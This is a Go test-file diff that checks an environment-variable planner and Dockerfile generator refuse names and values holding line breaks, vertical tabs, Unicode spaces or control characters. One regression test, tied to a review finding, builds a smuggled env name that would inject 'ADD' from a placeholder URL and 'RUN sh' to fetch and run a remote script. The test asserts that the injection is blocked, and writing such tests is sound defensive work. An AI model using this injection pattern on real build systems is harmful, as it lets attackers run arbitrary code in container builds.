@@ -65,7 +65,71 @@ func TestEnvPlanEscapes(t *testing.T) {
 }
 
 func TestEnvPlanRefusesALineBreak(t *testing.T) {
-	if _, err := EnvPlan([]string{"A=one\ntwo"}, ""); err == nil {
-		t.Error("a value with a line break was accepted")
+	r, err := EnvPlan([]string{"A=one\ntwo", "B=ok"}, "")
+	if err != nil {
+		t.Fatal(err)
+	}
+	if len(r.Keep) != 1 || r.Keep[0].Name != "B" || len(r.Refused) != 1 || !strings.HasPrefix(r.Refused[0], "A (") {
+		t.Errorf("keep %+v, refused %v", r.Keep, r.Refused)
+	}
+}
+
+func TestEnvPlanRefusesControlAndUnicodeSpaces(t *testing.T) {
+	for _, v := range []string{"a\tb", "a\vb", "a\fb", "a\u00a0b", "a\u2028b", "a\u0085b", "a\x00b", "a\rb"} {
+		r, _ := EnvPlan([]string{"A=" + v}, "")
+		if len(r.Keep) != 0 || len(r.Refused) != 1 {
+			t.Errorf("value %q: keep %+v, refused %v", v, r.Keep, r.Refused)
+		}
+	}
+	r, _ := EnvPlan([]string{"JAVA_OPTS=-Xms1g -Xmx2g"}, "")
+	if len(r.Keep) != 1 || len(r.Refused) != 0 {
+		t.Errorf("a plain space was refused: %+v %v", r.Keep, r.Refused)
+	}
+}
+
+func TestEnvPlanNames(t *testing.T) {
+	for _, n := range []string{"A.B", "a-b", "_X", "X1"} {
+		r, _ := EnvPlan([]string{n + "=v"}, "")
+		if len(r.Keep) != 1 {
+			t.Errorf("name %q was refused: %v", n, r.Refused)
+		}
+	}
+	for _, n := range []string{"1A", "A B", "A\vB", "A\nB", "A\"B", "A$B", "A\\B", "A:B", "A\u00a0B"} {
+		r, _ := EnvPlan([]string{n + "=v"}, "")
+		if len(r.Keep) != 0 || len(r.Refused) != 1 {
+			t.Errorf("name %q: keep %+v, refused %v", n, r.Keep, r.Refused)
+		}
+	}
+}
+
+// the instructions of the Dockerfile are not made from the environment: the text and the name that EnvPlan
+// refuses are refused by Dockerfile too, if they are given to it.
+func TestDockerfileRefusesAnEnvNameAndValueOfItsOwn(t *testing.T) {
+	for _, e := range []EnvVar{{"A\vB", "x"}, {"A", "x\vy"}, {"A B", "x"}, {"A", "x\u2028y"}} {
+		if _, err := Dockerfile(Spec{Base: "b:1", Original: "o:1", Copies: []string{"/a"}, Env: []EnvVar{e}}); err == nil {
+			t.Errorf("%+v was written", e)
+		}
+	}
+}
+
+// R1 of the review: a name of the environment with a line break (and \v, which the
+// Dockerfile parser takes as a blank) adds instructions to the Dockerfile.
+func TestEnvNameWithLineBreakAddsNoInstruction(t *testing.T) {
+	env := []string{"X\v1\nADD\vhttp://example.invalid/s\v/s\nRUN\vsh</s\n#=v"}
+	r, err := EnvPlan(env, "")
+	if err != nil {
+		t.Fatal(err)
+	}
+	if len(r.Keep) != 0 || len(r.Refused) != 1 {
+		t.Errorf("keep %+v, refused %v", r.Keep, r.Refused)
+	}
+	text, err := Dockerfile(Spec{Base: "eclipse-temurin:21-jre", Original: "o:1", Copies: []string{"/app"}, Env: r.Keep})
+	if err != nil {
+		t.Fatal(err)
+	}
+	for _, l := range strings.Split(text, "\n") {
+		if strings.HasPrefix(l, "ADD") || strings.HasPrefix(l, "RUN") {
+			t.Errorf("an instruction came from the environment: %q in\n%s", l, text)
+		}
 	}
 }
